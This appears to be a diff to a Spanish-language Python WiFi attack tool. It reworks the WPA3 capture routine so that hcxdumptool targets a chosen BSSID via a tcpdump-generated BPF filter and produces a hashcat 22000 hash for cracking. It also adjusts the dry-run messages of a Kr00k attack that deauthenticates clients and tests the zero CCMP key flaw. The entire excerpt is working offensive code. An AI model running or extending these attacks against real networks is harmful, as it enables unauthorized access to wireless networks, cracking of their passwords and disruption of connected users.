@@ -1554,12 +1554,29 @@ def wpa3(interfaz, bssid, canal, segundos=60, seco=False):
     try:
         cap = carpeta / "sae.pcapng"
         bitacora = carpeta / "hcxdumptool.log"
+        orden = [hcx, "-i", interfaz, "-c",
+                 f"{canal}{'a' if canal <= 14 else 'b'}"]
+        if bssid:
+            # hcxdumptool >= 6.x no tiene -o: el objetivo se fija con un
+            # filtro BPF (wlan addr3), como recomienda su propia ayuda.
+            tcpdump, filtro = binario("tcpdump"), carpeta / "objetivo.bpf"
+            try:
+                r = (subprocess.run([tcpdump, "-s", "1024", "-y",
+                                     "IEEE802_11_RADIO", "-ddd",
+                                     "wlan addr3 " + bssid],
+                                    capture_output=True, text=True,
+                                    timeout=15, check=False)
+                     if tcpdump else None)
+                if r and r.returncode == 0 and r.stdout.strip():
+                    filtro.write_text(r.stdout)
+                    orden += ["--bpf=" + str(filtro)]
+            except (OSError, subprocess.SubprocessError):
+                pass
+        orden += ["-w", str(cap)]
         with open(os.devnull, "wb") as nada, bitacora.open("wb") as registro:
             subprocess.run(["timeout", "--signal=INT", "--kill-after=3s",
-                            str(segundos), hcx, "-i", interfaz, "-c",
-                            f"{canal}{'a' if canal <= 14 else 'b'}",
-                            "-o", bssid.replace(":", "").lower(),
-                            "-w", str(cap)], stdout=registro, stderr=nada,
+                            str(segundos)] + orden,
+                           stdout=registro, stderr=nada,
                            check=False, preexec_fn=limitar_captura)
         sae = "sae" in bitacora.read_text(errors="replace").lower()
         hash_22000 = carpeta / "objetivo.22000"
@@ -1623,8 +1640,10 @@ def kr00k(interfaz, bssid, canal, cliente=None, segundos=60, inyector=None,
     if seco:
         if captura:
             print(('Plan: ' + t('wifi.kr00k.plan_offline', 'probar clave CCMP cero en {value} (tramas de {detail})', value=captura, detail=cliente or bssid)))
+        elif inyector:
+            print(('Plan: ' + t('wifi.kr00k.plan', 'deauth a {detail} desde {extra} + {value}s de captura en {interf} y prueba de clave CCMP cero', value=segundos, detail=cliente or bssid, extra=inyector, interf=interfaz)))
         else:
-            print(('Plan: ' + t('wifi.kr00k.plan', 'deauth a {detail} desde {extra} + {value}s de captura en {interf} y prueba de clave CCMP cero', value=segundos, detail=cliente or bssid, extra=inyector or interfaz, interf=interfaz)))
+            print(('Plan: ' + t('wifi.kr00k.plan_passive', 'captura pasiva de {value}s en {interf} (sin deauth) y prueba de clave CCMP cero de {detail}', value=segundos, interf=interfaz, detail=cliente or bssid)))
         return 0
     if captura:
         pcap = Path(captura)
